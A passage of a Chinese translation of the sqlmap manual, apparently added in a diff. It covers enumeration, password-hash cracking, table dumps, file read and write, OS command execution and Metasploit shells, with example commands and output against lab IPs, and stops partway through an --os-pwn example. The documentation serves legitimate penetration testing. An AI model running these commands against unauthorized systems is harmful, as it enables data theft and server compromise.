+[xx:xx:04] [INFO] fetching server hostname
+[xx:xx:04] [INFO] retrieved: debian-5.0-i386
+hostname:    'debian-5.0-i386'
+
+</code></pre>
+<h3>检测当前会话用户是否为数据库管理员</h3>
+<p>开关：<code>--is-dba</code></p>
+<p>可以检测当前 DBMS 会话用户是否为数据库管理员，也称为 DBA。如果是，sqlmap 将返回 <code>True</code>，否则返回 <code>False</code>。</p>
+<h3>列出 DBMS 所有用户</h3>
+<p>开关：<code>--users</code></p>
+<p>如果当前会话用户对包含 DBMS 用户信息的系统表有读取权限，可以枚举用户列表。</p>
+<h3>列出和破解 DBMS 用户的密码哈希</h3>
+<p>开关：<code>--passwords</code></p>
+<p>如果当前会话用户对包含 DBMS 用户密码信息的系统表有读取权限，则可以枚举每个 DBMS 用户的密码哈希值。sqlmap 将会枚举所有用户，及一一对应的用户密码哈希。</p>
+<p>针对 PostgreSQL 目标的示例：</p>
+<pre><code>$ python sqlmap.py -u "http://192.168.136.131/sqlmap/pgsql/get_int.php?id=1" --\
+passwords -v 1
+
+[...]
+back-end DBMS: PostgreSQL
+[hh:mm:38] [INFO] fetching database users password hashes
+do you want to use dictionary attack on retrieved password hashes? [Y/n/q] y
+[hh:mm:42] [INFO] using hash method: 'postgres_passwd'
+what's the dictionary's location? [/software/sqlmap/txt/wordlist.txt] 
+[hh:mm:46] [INFO] loading dictionary from: '/software/sqlmap/txt/wordlist.txt'
+do you want to use common password suffixes? (slow!) [y/N] n
+[hh:mm:48] [INFO] starting dictionary attack (postgres_passwd)
+[hh:mm:49] [INFO] found: 'testpass' for user: 'testuser'
+[hh:mm:50] [INFO] found: 'testpass' for user: 'postgres'
+database management system users password hashes:
+[*] postgres [1]:
+    password hash: md5d7d880f96044b72d0bba108ace96d1e4
+    clear-text password: testpass
+[*] testuser [1]:
+    password hash: md599e5ea7a6f7c3269995cba3927fd0093
+    clear-text password: testpass
+
+</code></pre>
+<p>以上例子中，sqlmap 不仅枚举了 DBMS 用户及其密码，而且识别出密码哈希格式属于PostgreSQL，并询问用户是否使用字典文件进行散列测试，并识别出了用户 <code>postgres</code> 的明文密码，它通常是 DBA，被识别出的还有用户 <code>testuser</code> 的密码。</p>
+<p>对于可以枚举用户密码哈希的 DBMS 都已实现了此功能，包括 Oracle 和 Microsoft SQL Server 2005 及后续版本。</p>
+<p>你还可以使用 <code>-U</code> 选项来指定要枚举的特定用户，并破解其对应密码哈希。如果你提供 <code>CU</code> 作为用户名，它会将其视为当前用户的别名，并将获取此用户的密码哈希值。</p>
+<h3>列出 DBMS 所有用户权限</h3>
+<p>开关：<code>--privileges</code></p>
+<p>如果当前会话用户对包含 DBMS 用户信息的系统表有读取权限，则可以枚举出每个 DBMS 用户的权限。根据权限信息，sqlmap 还将显示出哪些是数据库管理员。</p>
+<p>你还可以使用 <code>-U</code> 选项来指定要枚举出权限的用户。</p>
+<p>如果你提供 <code>CU</code> 作为用户名，它会将其视为当前用户的别名，并将获取此用户的权限信息。</p>
+<p>在 Microsoft SQL Server 中，此功能将显示每个用户是否为数据库管理员，而不是所有用户的权限列表。</p>
+<h3>列出 DBMS 所有用户角色</h3>
+<p>开关：<code>--roles</code></p>
+<p>如果当前会话用户对包含 DBMS 用户信息的系统表有读取权限，则可以枚举出每个 DBMS 用户的角色。</p>
+<p>你还可以使用 <code>-U</code> 选项来指定要枚举出角色的用户。</p>
+<p>如果你提供 <code>CU</code> 作为用户名，它会将其视为当前用户的别名，并将获取此用户的角色信息。</p>
+<p>此功能仅在 DBMS 为 Oracle 时可用。</p>
+<h3>列出 DBMS 所有数据库</h3>
+<p>开关：<code>--dbs</code></p>
+<p>如果当前会话用户对包含 DBMS 可用数据库信息的系统表有读取权限，则可以枚举出当前数据库列表。</p>
+<h3>枚举数据表</h3>
+<p>开关和选项：<code>--tables</code>，<code>--exclude-sysdbs</code> 和 <code>-D</code></p>
+<p>如果当前会话用户对包含 DBMS 数据表信息的系统表有读取权限，则可以枚举出特定 DBMS 的数据表。</p>
+<p>如果你不使用选项 <code>-D</code> 来指定数据库，则 sqlmap 将枚举所有 DBMS 数据库的表。</p>
+<p>你还可以提供开关 <code>--exclude-sysdbs</code> 以排除所有的系统数据库。</p>
+<p>注意，对于 Oracle，你需要提供 <code>TABLESPACE_NAME</code> 而不是数据库名称。</p>
+<h3>枚举数据表的列名</h3>
+<p>开关和选项：<code>--columns</code>，<code>-C</code>，<code>-T</code> 和 <code>-D</code></p>
+<p>如果当前会话用户对包含 DBMS 数据表信息的系统表有读取权限，则可以枚举出特定数据表的列名。sqlmap 还将枚举所有列的数据类型。</p>
+<p>此功能可使用选项 <code>-T</code> 来指定表名，还可以使用选项 <code>-D</code> 来指定数据库名称。如果未指定数据库名称，将使用当前的数据库名称。你还可以使用选项 <code>-C</code> 来指定要枚举的表列名。</p>
+<p>针对 SQLite 目标的示例：</p>
+<pre><code>$ python sqlmap.py -u "http://192.168.136.131/sqlmap/sqlite/get_int.php?id=1" -\
+-columns -D testdb -T users -C name
+[...]
+Database: SQLite_masterdb
+Table: users
+[3 columns]
++---------+---------+
+| Column  | Type    |
++---------+---------+
+| id      | INTEGER |
+| name    | TEXT    |
+| surname | TEXT    |
++---------+---------+
+
+</code></pre>
+<p>注意，对于 PostgreSQL，你需要提供 <code>public</code> 或系统数据库的名称。这是因为不可能枚举其他数据库表，只能枚举出 Web 应用程序用户连接到的数据库模式下的表，它们总是以 <code>public</code> 为别名。</p>
+<h3>枚举 DBMS 模式</h3>
+<p>开关：<code>--schema</code> 和 <code>--exclude-sysdbs</code></p>
+<p>用户可以使用此开关获取 DBMS 模式。模式列表将包含所有数据库、表和列以及它们各自的类型。结合 <code>--exclude-sysdbs</code>，只有包含非系统数据库的模式才会被获取并显示出来。</p>
+<p>针对 MySQL 目标的示例：</p>
+<pre><code>$ python sqlmap.py -u "http://192.168.48.130/sqlmap/mysql/get_int.php?id=1" --s\
+chema--batch --exclude-sysdbs
+
+[...]
+Database: owasp10
+Table: accounts
+[4 columns]
++-------------+---------+
+| Column      | Type    |
++-------------+---------+
+| cid         | int(11) |
+| mysignature | text    |
+| password    | text    |
+| username    | text    |
++-------------+---------+
+
+Database: owasp10
+Table: blogs_table
+[4 columns]
++--------------+----------+
+| Column       | Type     |
++--------------+----------+
+| date         | datetime |
+| blogger_name | text     |
+| cid          | int(11)  |
+| comment      | text     |
++--------------+----------+
+
+Database: owasp10
+Table: hitlog
+[6 columns]
++----------+----------+
+| Column   | Type     |
++----------+----------+
+| date     | datetime |
+| browser  | text     |
+| cid      | int(11)  |
+| hostname | text     |
+| ip       | text     |
+| referer  | text     |
++----------+----------+
+
+Database: testdb
+Table: users
+[3 columns]
++---------+---------------+
+| Column  | Type          |
++---------+---------------+
+| id      | int(11)       |
+| name    | varchar(500)  |
+| surname | varchar(1000) |
++---------+---------------+
+[...]
+
+</code></pre>
+<h3>获取数据表的数据条目数</h3>
+<p>开关：<code>--count</code></p>
+<p>如果用户想要在导出所需表数据之前知道表中的条目数，可以使用此开关。</p>
+<p>针对 Microsoft SQL Server 目标的示例：</p>
+<pre><code>$ python sqlmap.py -u "http://192.168.21.129/sqlmap/mssql/iis/get_int.asp?id=1"\
+ --count -D testdb
+[...]
+Database: testdb
++----------------+---------+
+| Table          | Entries |
++----------------+---------+
+| dbo.users      | 4       |
+| dbo.users_blob | 2       |
++----------------+---------+
+
+</code></pre>
+<h3>导出数据表条目</h3>
+<p>开关和选项：<code>--dump</code>，<code>-C</code>，<code>-T</code>，<code>-D</code>，<code>--start</code>，<code>--stop</code>，<code>--first</code>，<code>--last</code>，<code>--pivot-column</code>和 <code>--where</code></p>
+<p>如果当前会话用户对特定的数据表有读取权限，则可以导出数据表条目。</p>
+<p>此功能依赖选项 <code>-T</code> 来指定表名，还可以用选项 <code>-D</code> 来指定数据库名称。如果提供了表名而不提供数据库名，则会使用当前的数据库。</p>
+<p>针对 Firebird 目标的示例：</p>
+<pre><code>$ python sqlmap.py -u "http://192.168.136.131/sqlmap/firebird/get_int.php?id=1"\
+ --dump -T users
+[...]
+Database: Firebird_masterdb
+Table: USERS
+[4 entries]
++----+--------+------------+
+| ID | NAME   | SURNAME    |
++----+--------+------------+
+| 1  | luther | blisset    |
+| 2  | fluffy | bunny      |
+| 3  | wu     | ming       |
+| 4  | NULL   | nameisnull |
++----+--------+------------+
+
+</code></pre>
+<p>此开关也可用于导出指定数据库数据表的所有条目。你只需要提供开关 <code>--dump</code> 和选项 <code>-D</code>（不提供 <code>-T</code>和 <code>-C</code>）。</p>
+<p>你还可以使用选项 <code>-C</code> 提供一个以逗号分隔的特定列名列表来导出数据。</p>
+<p>sqlmap 还能会为每个表生成相应的 CSV 格式文本文件用于存储导出的数据。你可以通过提供大于或等于 <strong>1</strong>的详细程度级别来查看 sqlmap 所创建文件的绝对路径。</p>
+<p>如果只是想导出特定范围的条目，可以提供选项 <code>--start</code> 和/或 <code>--stop</code>，以指定要从哪条数据开始导出和在哪条数据停止。例如，如果仅导出第一个条目，就在命令行中提供 <code>--stop 1</code>。或者如果你只想导出第二和第三个条目，就提供 <code>--start 1</code> <code>--stop 3</code>。</p>
+<p>还可以使用选项 <code>--first</code> 和 <code>--last</code> 指定要导出的单个字符或特定范围的字符。例如，如果要导出条目的第三到第五个字符，就提供 <code>--first 3</code> <code>--last 5</code>。此功能仅适用于盲注技术，因为报错型注入和联合查询注入技术不管列数据条目的长度如何，发起的请求数量是完全相同的。</p>
+<p>有些情况下（例如：对于 Microsoft SQL Server，Sybase 和 SAP MaxDB），由于缺少类似的机制，无法使用 <code>OFFSET m, n</code> 直接导出表的数据。在这种情况下，sqlmap 通过确定最适合的 <code>pivot</code> 列（具有唯一值的列，一般是主键），并使用该列检索其他列值，以此来导出数据。如果因为自动选择的 <code>pivot</code> 列不适用（例如：由于缺少表导出结果）而需要强制使用特定列，你可以使用选项 <code>--pivot-column</code>（例如： <code>--pivot-column=id</code>）。</p>
+<p>如果要约束导出特定的列值（或范围），可以使用选项 <code>--where</code>。提供的逻辑运算将自动在 <code>WHERE</code> 子句内使用。例如，如果使用 <code>--where="id&gt;3"</code>，那么只有 <code>id</code> 值大于 3 的行会被获取（通过将 <code>WHERE id&gt;3</code> 附加到使用的查询语句中）。</p>
+<p>正如你可能已经注意到的，sqlmap 非常<strong>灵活</strong>：你可以将让其自动导出整个数据库表，或者非常精确地导出特定字符、列和范围的条目。</p>
+<h3>导出所有数据表条目</h3>
+<p>开关：<code>--dump-all</code> 和 <code>--exclude-sysdbs</code></p>
+<p>如果当前会话用户的读取权限允许，可以一次导出所有数据库表条目。</p>
+<p>你还可以提供开关 <code>--exclude-sysdbs</code> 以排除所有的系统数据库。在这种情况下，sqlmap 只会导出当前用户的数据库表条目。</p>
+<p>注意，对于 Microsoft SQL Server，<code>master</code> 数据库不被视为系统数据库，因为某些数据库管理员将其用作用户数据库。</p>
+<h3>搜索列，表或数据库</h3>
+<p>开关和选项：<code>--search</code>，<code>-C</code>，<code>-T</code>，<code>-D</code></p>
+<p>此开关允许你<strong>在所有数据库中搜索特定的数据库名和表名，在特定的数据表中搜索特定的列名</strong>。</p>
+<p>这非常有用，例如，要识别包含应用程序凭据的表，其中相关列的名称包含诸如 <em>name</em> 和 <em>pass</em> 这样的字符串。</p>
+<p>开关 <code>--search</code> 需要与以下支持选项一起使用：</p>
+<ul>
+<li>
+<code>-C</code>，附带以逗号分隔的列名列表来搜索整个 DBMS。</li>
+<li>
+<code>-T</code>，附带以逗号分隔的表名列表来搜索整个 DBMS。</li>
+<li>
+<code>-D</code>，附带以逗号分隔的数据库名列表来搜索整个 DBMS。</li>
+</ul>
+<h3>运行自定义 SQL 语句</h3>
+<p>选项和开关：<code>--sql-query</code> 和 <code>--sql-shell</code></p>
+<p>SQL 查询和 SQL shell 功能允许在 DBMS 上运行任意 SQL 语句。sqlmap 会自动解析提供的语句，确定哪种技术适合用于注入它，以及如何打包相应的 SQL payload。</p>
+<p>如果查询是 <code>SELECT</code> 语句，sqlmap 将获取其输出。否则，如果 Web 应用程序的后端 DBMS 支持多语句，它将通过堆查询注入技术执行查询。注意，某些 Web 应用程序技术不支持特定 DBMS 上的堆查询。例如，当后端 DBMS 是 MySQL 时，PHP 不支持堆查询，但是当后端 DBMS 是 PostgreSQL 时，它是支持的。</p>
+<p>针对 Microsoft SQL Server 2000 目标的示例：</p>
+<pre><code>$ python sqlmap.py -u "http://192.168.136.131/sqlmap/mssql/get_int.php?id=1" --\
+sql-query "SELECT 'foo'" -v 1
+
+[...]
+[hh:mm:14] [INFO] fetching SQL SELECT query output: 'SELECT 'foo''
+[hh:mm:14] [INFO] retrieved: foo
+SELECT 'foo':    'foo'
+
+$ python sqlmap.py -u "http://192.168.136.131/sqlmap/mssql/get_int.php?id=1" --\
+sql-query "SELECT 'foo'，'bar'" -v 2
+
+[...]
+[hh:mm:50] [INFO] fetching SQL SELECT query output: 'SELECT 'foo', 'bar''
+[hh:mm:50] [INFO] the SQL query provided has more than a field. sqlmap will now 
+unpack it into distinct queries to be able to retrieve the output even if we are
+ going blind
+[hh:mm:50] [DEBUG] query: SELECT ISNULL(CAST((CHAR(102)+CHAR(111)+CHAR(111)) AS 
+VARCHAR(8000)), (CHAR(32)))
+[hh:mm:50] [INFO] retrieved: foo
+[hh:mm:50] [DEBUG] performed 27 queries in 0 seconds
+[hh:mm:50] [DEBUG] query: SELECT ISNULL(CAST((CHAR(98)+CHAR(97)+CHAR(114)) AS VA
+RCHAR(8000)), (CHAR(32)))
+[hh:mm:50] [INFO] retrieved: bar
+[hh:mm:50] [DEBUG] performed 27 queries in 0 seconds
+SELECT 'foo', 'bar':    'foo, bar'
+
+</code></pre>
+<p>如你所见，sqlmap 将提供的查询分解为两个不同的 <code>SELECT</code> 语句，然后单独获取每个查询的输出。</p>
+<p>如果提供的查询是一个 <code>SELECT</code> 语句并包含一个 <code>FROM</code> 子句，sqlmap 会询问你是否可以返回多个条目。在这种情况下，它知道如何解析返回的结果，逐条计算指定的条目数量，并给出相关输出。</p>
+<p>SQL shell 选项允许你以交互方式运行自己的 SQL 语句，就像直接连接到 DBMS 的 SQL 控制台。此功能还提供 TAB 补全和输入历史支持。</p>
+</details>
+<h2>暴力破解：</h2>
+<pre><code>以下选项用于暴力破解测试
+</code></pre>
+<pre><code>    --common-tables     检测常见的表名是否存在
+    --common-columns    检测常用的列名是否存在
+</code></pre>
+<details>
+<summary>
+暴力破解</summary>
+<h3>暴力破解表名</h3>
+<p>开关：<code>--common-tables</code></p>
+<p>在某些场景下，开关 <code>--tables</code> 并不能用于获取数据库中表的名称。这样的场景通常会在如下情况下发生：</p>
+<ul>
+<li>DBMS 是 <strong>&lt; 5.0</strong> 版本的 MySQL，它们不具备 <code>information_schema</code>。</li>
+<li>DBMS 是微软的 Access 数据库，并且其中的系统表 <code>MSysObjects</code> 默认设置不可读。</li>
+<li>当前会话用户对 DBMS 中存储数据表定义的系统表没有读权限。</li>
+</ul>
+<p>如果出现前面两个场景中的任意一个，并且你开启了 <code>--tables</code> 开关，sqlmap 则会提示你是否使用暴力破解技术。因而，就算出现上面两个场景之一，只要你开启了 <code>--common-tables</code>，sqlmap 仍然可以识别出部分系统数据表。sqlmap 会尝试对系统表进行暴力破解，试图找出 DBMS 中存在的常见数据表。</p>
+<p>常见的数据表名列表存储在 <code>txt/common-tables.txt</code>，支持用户进行任意修改。</p>
+<p>针对 MySQL 4.1 目标的例子：</p>
+<pre><code>$ python sqlmap.py -u "http://192.168.136.129/mysql/get_int_4.php?id=1" --commo\
+n-tables -D testdb --banner
+
+[...]
+[hh:mm:39] [INFO] testing MySQL
+[hh:mm:39] [INFO] confirming MySQL
+[hh:mm:40] [INFO] the back-end DBMS is MySQL
+[hh:mm:40] [INFO] fetching banner
+web server operating system: Windows
+web application technology: PHP 5.3.1, Apache 2.2.14
+back-end DBMS operating system: Windows
+back-end DBMS: MySQL &lt; 5.0.0
+banner:    '4.1.21-community-nt'
+
+[hh:mm:40] [INFO] checking table existence using items from '/software/sqlmap/tx
+t/common-tables.txt'
+[hh:mm:40] [INFO] adding words used on web page to the check list
+please enter number of threads? [Enter for 1 (current)] 8
+[hh:mm:43] [INFO] retrieved: users
+
+Database: testdb
+[1 table]
++-------+
+| users |
++-------+
+
+</code></pre>
+<h3>暴力破解列名</h3>
+<p>开关：<code>--common-columns</code></p>
+<p>对于任意数据表，可能存在开启了开关 <code>--columns</code> 之后仍不能够获取数据库表的列名的情况。这样的场景通常会在如下情况下发生：</p>
+<ul>
+<li>DBMS 是 <strong>&lt; 5.0</strong> 版本的 MySQL，它们不具备 <code>information_schema</code>。</li>
+<li>DBMS 是微软的 Access 数据库，相对应的列名信息在数据库系统表中不存在。</li>
+<li>当前会话用户对 DBMS 中存储数据表定义的系统表没有读权限。</li>
+</ul>
+<p>如果出现前面两个场景中的任意一个，并且你开启了 <code>--columns</code> 开关，sqlmap 则会提示你是否使用暴力破解技术。因而，就算出现上面两个场景之一，只要你开启了 <code>--common-columns</code>，sqlmap 仍然可以识别出部分系统数据表。sqlmap 会尝试对系统表进行暴力破解，试图找出 DBMS 中存在的常见数据表列名。</p>
+<p>常见的数据表名列表存储在 <code>txt/common-columns.txt</code>，支持用户进行任意修改。</p>
+</details>
+<h2>用户自定义函数注入：</h2>
+<pre><code>以下选项用于创建用户自定义函数
+</code></pre>
+<pre><code>    --udf-inject        注入用户自定义函数
+    --shared-lib=SHLIB  共享库的本地路径
+</code></pre>
+<details>
+<summary>
+用户自定义函数注入</summary>
+<h3>注入用户自定义函数（UDF）</h3>
+<p>开关和选项：<code>--udf-inject</code> 和 <code>--shared-lib</code></p>
+<p>你可以通过编译 MySQL 或 PostgreSQL 共享库（在 Windows 上为 DLL，在 Linux/Unix 上为共享对象（shared object））来注入自己的用户自定义函数（UDFs），然后将本地存储共享库的目录路径提供给 sqlmap。sqlmap 会根据你的选择决定下一步是向数据库服务器文件系统上传共享库到还是创建用户自定义函数。当你完成注入 UDFs 的使用后，sqlmap 还可以将它们从数据库中删除。</p>
+<ul>
+<li>
+</li>
+</ul>
+<p>这些技术在白皮书<a href="http://www.slideshare.net/inquis/advanced-sql-injection-to-operating-system-full-control-whitepaper-4633857" rel="noopener noreferrer nofollow ugc">通过高级 SQL 注入完全控制操作系统</a>中有详细介绍。</p>
+<p>使用选项 <code>--udf-inject</code> 并按照说明进行操作即可。</p>
+<p>如果需要，也可以使用 <code>--shared-lib</code> 选项通过命令行指定共享库的本地文件系统路径。否则 sqlmap 会在运行时向你询问路径。</p>
+<p>此功能仅在 DBMS 为 MySQL 或 PostgreSQL 时有用。</p>
+</details>
+<h2>访问文件系统：</h2>
+<pre><code>以下选项用于访问后端数据库管理系统的底层文件系统
+</code></pre>
+<pre><code>    --file-read=RFILE   读取后端 DBMS 文件系统中的文件
+    --file-write=WFILE  写入后端 DBMS 文件系统中的文件
+    --file-dest=DFILE   使用文件绝对路径写入到后端 DBMS
+</code></pre>
+<details>
+<summary>
+访问文件系统</summary>
+<h3>读取数据库服务器文件系统文件</h3>
+<p>选项：<code>--file-read</code></p>
+<p>当后端 DBMS 为 MySQL，PostgreSQL 或者 Microsoft SQL Server，并且当前会话用户拥有利用数据库特定功能和相关架构弱点的权限时，sqlmap 能够直接读取底层文件系统中文件的内容。文件可以是文本文件或者二进制文件，sqlmap 都能够正确地处理相关文件。</p>
+<p>这些技术的相关详情可见白皮书<a href="http://www.slideshare.net/inquis/advanced-sql-injection-to-operating-system-full-control-whitepaper-4633857" rel="noopener noreferrer nofollow ugc">通过高级 SQL 注入完全控制操作系统</a>。</p>
+<p>下面是以 Microsoft SQL Server 2005 为目标，获取二进制文件的例子：</p>
+<pre><code>$ python sqlmap.py -u "http://192.168.136.129/sqlmap/mssql/iis/get_str2.asp?nam\
+e=luther" --file-read "C:/example.exe" -v 1
+
+[...]
+[hh:mm:49] [INFO] the back-end DBMS is Microsoft SQL Server
+web server operating system: Windows 2000
+web application technology: ASP.NET, Microsoft IIS 6.0, ASP
+back-end DBMS: Microsoft SQL Server 2005
+
+[hh:mm:50] [INFO] fetching file: 'C:/example.exe'
+[hh:mm:50] [INFO] the SQL query provided returns 3 entries
+C:/example.exe file saved to:    '/software/sqlmap/output/192.168.136.129/files/
+C__example.exe'
+[...]
+
+$ ls -l output/192.168.136.129/files/C__example.exe 
+-rw-r--r-- 1 inquis inquis 2560 2011-MM-DD hh:mm output/192.168.136.129/files/C_
+_example.exe
+
+$ file output/192.168.136.129/files/C__example.exe 
+output/192.168.136.129/files/C__example.exe: PE32 executable for MS Windows (GUI
+) Intel 80386 32-bit
+
+</code></pre>
+<h3>向数据库服务器的文件系统上传文件</h3>
+<p>选项：<code>--file-write</code> 和 <code>--file-dest</code></p>
+<p>当后端 DBMS 为 MySQL，PostgreSQL 或者 Microsoft SQL Server，并且当前会话用户拥有利用数据库特定功能和相关架构弱点的权限时，sqlmap 能够向数据库服务器文件系统上传一个本地文件。文件可以是文本文件或者二进制文件，sqlmap 都能够正确地处理相关文件。</p>
+<p>这些技术的相关详情可见白皮书<a href="http://www.slideshare.net/inquis/advanced-sql-injection-to-operating-system-full-control-whitepaper-4633857" rel="noopener noreferrer nofollow ugc">通过高级 SQL 注入完全控制操作系统</a>。</p>
+<p>下面是以 MySQL 为目标，向服务器提交一个经过 UPX 压缩的二进制文件的例子：</p>
+<pre><code>$ file /software/nc.exe.packed 
+/software/nc.exe.packed: PE32 executable for MS Windows (console) Intel 80386 32
+-bit
+
+$ ls -l /software/nc.exe.packed
+-rwxr-xr-x 1 inquis inquis 31744 2009-MM-DD hh:mm /software/nc.exe.packed
+
+$ python sqlmap.py -u "http://192.168.136.129/sqlmap/mysql/get_int.aspx?id=1" -\
+-file-write "/software/nc.exe.packed" --file-dest "C:/WINDOWS/Temp/nc.exe" -v 1
+
+[...]
+[hh:mm:29] [INFO] the back-end DBMS is MySQL
+web server operating system: Windows 2003 or 2008
+web application technology: ASP.NET, Microsoft IIS 6.0, ASP.NET 2.0.50727
+back-end DBMS: MySQL &gt;= 5.0.0
+
+[...]
+do you want confirmation that the file 'C:/WINDOWS/Temp/nc.exe' has been success
+fully written on the back-end DBMS file system? [Y/n] y
+[hh:mm:52] [INFO] retrieved: 31744
+[hh:mm:52] [INFO] the file has been successfully written and its size is 31744 b
+ytes, same size as the local file '/software/nc.exe.packed'
+</code></pre>
+</details>
+<h2>访问操作系统：</h2>
+<pre><code>以下选项用于访问后端数据库管理系统的底层操作系统
+</code></pre>
+<pre><code>    --os-cmd=OSCMD      执行操作系统命令
+    --os-shell          调出交互式操作系统 shell
+    --os-pwn            调出 OOB shell，Meterpreter 或 VNC
+    --os-smbrelay       一键调出 OOB shell，Meterpreter 或 VNC
+    --os-bof            利用存储过程的缓冲区溢出
+    --priv-esc          数据库进程用户提权
+    --msf-path=MSFPATH  Metasploit 框架的本地安装路径
+    --tmp-path=TMPPATH  远程临时文件目录的绝对路径
+</code></pre>
+<details>
+<summary>
+访问操作系统</summary>
+<h3>运行任意操作系统命令</h3>
+<p>选项和开关：<code>--os-cmd</code> 和 <code>--os-shell</code></p>
+<p>当后端 DBMS 为 MySQL，PostgreSQL 或 Microsoft SQL Server，并且当前会话用户拥有对数据库特定功能和相关架构特性的利用权限时，sqlmap 能够在<strong>数据库所在服务器的操作系统上运行任意的命令</strong>。</p>
+<p>在 MySQL 和 PostgreSQL 中，sqlmap 可以上传（通过前面描述的文件上传功能）一个包含两个用户自定义函数——分别为 <code>sys_exec()</code> 和 <code>sys_eval()</code> 的共享库（二进制文件），然后在数据库中创建出两个对应函数，并调用对应函数执行特定的命令，并允许用户选择是否打印出相关命令执行的结果。在 Microsoft SQL Server 中，sqlmap 会利用 <code>xp_cmdshell</code> 存储过程：如果该存储过程被关闭了（Microsoft SQL Server 的 2005 及以上版本默认关闭），sqlmap 则会将其重新打开；如果该存储过程不存在，sqlmap 则会重新创建它。</p>
+<p>当用户请求标准输出，sqlmap 将使用任何可用的 SQL 注入技术（盲注、带内注入、报错型注入）去获取对应结果。相反，如果无需标准输出对应结果，sqlmap 则会使用堆查询注入技术执行相关的命令。</p>
+<p>这些技术的相关详情可见白皮书<a href="http://www.slideshare.net/inquis/advanced-sql-injection-to-operating-system-full-control-whitepaper-4633857" rel="noopener noreferrer nofollow ugc">通过高级 SQL 注入，对操作系统进行完全控制</a>。</p>
+<p>针对 PostgreSQL 目标的示例：</p>
+<pre><code>$ python sqlmap.py -u "http://192.168.136.131/sqlmap/pgsql/get_int.php?id=1" --\
+os-cmd id -v 1
+
+[...]
+web application technology: PHP 5.2.6, Apache 2.2.9
+back-end DBMS: PostgreSQL
+[hh:mm:12] [INFO] fingerprinting the back-end DBMS operating system
+[hh:mm:12] [INFO] the back-end DBMS operating system is Linux
+[hh:mm:12] [INFO] testing if current user is DBA
+[hh:mm:12] [INFO] detecting back-end DBMS version from its banner
+[hh:mm:12] [INFO] checking if UDF 'sys_eval' already exist
+[hh:mm:12] [INFO] checking if UDF 'sys_exec' already exist
+[hh:mm:12] [INFO] creating UDF 'sys_eval' from the binary UDF file
+[hh:mm:12] [INFO] creating UDF 'sys_exec' from the binary UDF file
+do you want to retrieve the command standard output? [Y/n/a] y
+command standard output:    'uid=104(postgres) gid=106(postgres) groups=106(post
+gres)'
+
+[hh:mm:19] [INFO] cleaning up the database management system
+do you want to remove UDF 'sys_eval'? [Y/n] y
+do you want to remove UDF 'sys_exec'? [Y/n] y
+[hh:mm:23] [INFO] database management system cleanup finished
+[hh:mm:23] [WARNING] remember that UDF shared object files saved on the file sys
+tem can only be deleted manually
+
+</code></pre>
+<p>sqlmap 还支持模拟 shell 输入，你可以输入任意命令以执行。对应的选项是 <code>--os-shell</code>，并且和 <code>--sql-shell</code> 一样，具备 TAB 补全和记录历史命令的功能。</p>
+<p>如果堆查询没有被 Web 应用（例如：PHP 或 ASP 且后端 DBMS 为 MySQL）识别出来，并且 DBMS 为 MySQL，假如后端 DBMS 和 Web 服务器在同一台服务器上，则仍可以通过利用 <code>SELECT</code> 语句中的 <code>INTO OUTFILE</code>，在 Web 服务器根目录中的可写目录中创建 Web 后门，从而执行命令。sqlmap 支持上述功能并允许用户提供一个逗号分隔、用于指定根目录子目录的列表，从而尝试上传 Web 文件传输器和后续的 Web 后门。sqlmap 有以下几种语言的 Web 文件传输器和后门：</p>
+<ul>
+<li>ASP</li>
+<li><a href="http://ASP.NET" rel="noopener noreferrer nofollow ugc">ASP.NET</a></li>
+<li>JSP</li>
+<li>PHP</li>
+</ul>
+<h3>有状态带外连接：Meterpreter &amp; friends</h3>
+<p>开关和选项：<code>--os-pwn</code>，<code>--os-smbrelay</code>，<code>--os-bof</code>，<code>--priv-esc</code>，<code>--msf-path</code> 和 <code>--tmp-path</code></p>
+<p>当后端 DBMS 为 MySQL，PostgreSQL 或 Microsoft SQL Server 时，并且当前会话用户拥有对数据库特定功能和架构缺陷的利用权限时，sqlmap 能够在<strong>攻击者机器与数据库服务器之间建立起有状态带外 TCP 连接</strong>。根据用户的选择，该连接可以是交互式命令行、Meterpreter 会话、或者图形用户界面（VNC）会话。</p>
+<p>sqlmap 依赖 Metasploit 创建 shellcode，并实现了四种不同的技术在数据库服务器上执行它。这些技术分别是：</p>
+<ul>
+<li>通过 sqlmap 的用户自定义函数 <code>sys_bineval()</code> 在数据库<strong>内存中执行 Metasploit shellcode</strong>。MySQL 和 PostgreSQL 支持该技术，通过开关 <code>--os-pwn</code> 启用。</li>
+<li>通过 sqlmap 的用户自定义函数 <code>sys_exec()</code> 向 MySQL 和 PostgreSQL 上传一个 Metasploit <strong>独立 payload 传输器</strong>并执行，对于 Microsoft SQL Server 则是使用 <code>xp_cmdshell()</code> 函数，通过开关 <code>--os-pwn</code> 启用。</li>
+<li>通过进行从数据库服务器到攻击者机器（由 Metasploit <code>smb_relay</code> 服务监听）之间的 UNC 路径请求的 <strong>SMB 反射攻击</strong>（<a href="http://www.microsoft.com/technet/security/Bulletin/MS08-068.mspx" rel="noopener noreferrer nofollow ugc">MS08-068</a>）来执行 Metasploit shellcode。当 sqlmap 运行于具有高权限（<code>uid=0</code>）的 Linux/Unix 上，且目标 DBMS 以 Windows 管理员身份运行时支持该技术，通过开关 <code>--os-smbrelay</code> 启用。</li>
+<li>通过利用 <strong>Microsoft SQL Server 2000 和 2005 的 <code>sp_replwritetovarbin</code> 存储过程堆缓冲区溢出</strong>（<a href="http://www.microsoft.com/technet/security/bulletin/ms09-004.mspx" rel="noopener noreferrer nofollow ugc">MS09-004</a>）在数据库内存中执行 Metasploit shellcode。sqlmap 使用自己的 exploit，自动绕过 DEP 内存保护来触发漏洞，但它依赖 Metasploit 生成 shellcode，以便在成功利用时执行，通过开关 <code>--os-bof</code> 启用。</li>
+</ul>
+<p>相关的技术详情可见于白皮书<a href="http://www.slideshare.net/inquis/advanced-sql-injection-to-operating-system-full-control-whitepaper-4633857" rel="noopener noreferrer nofollow ugc">通过高级 SQL 注入完全控制操作系统</a>和幻灯片<a href="http://www.slideshare.net/inquis/expanding-the-control-over-the-operating-system-from-the-database" rel="noopener noreferrer nofollow ugc">将控制由数据库层面拓展到操作系统</a>。</p>
+<p>针对 MySQL 目标的示例：</p>
+<pre><code>$ python sqlmap.py -u "http://192.168.136.129/sqlmap/mysql/iis/get_int_55.aspx?\
+id=1" --os-pwn --msf-path /software/metasploit
+
+[...]
+[hh:mm:31] [INFO] the back-end DBMS is MySQL
+web server operating system: Windows 2003
+web application technology: ASP.NET, ASP.NET 4.0.30319, Microsoft IIS 6.0
+back-end DBMS: MySQL 5.0
+[hh:mm:31] [INFO] fingerprinting the back-end DBMS operating system
+[hh:mm:31] [INFO] the back-end DBMS operating system is Windows
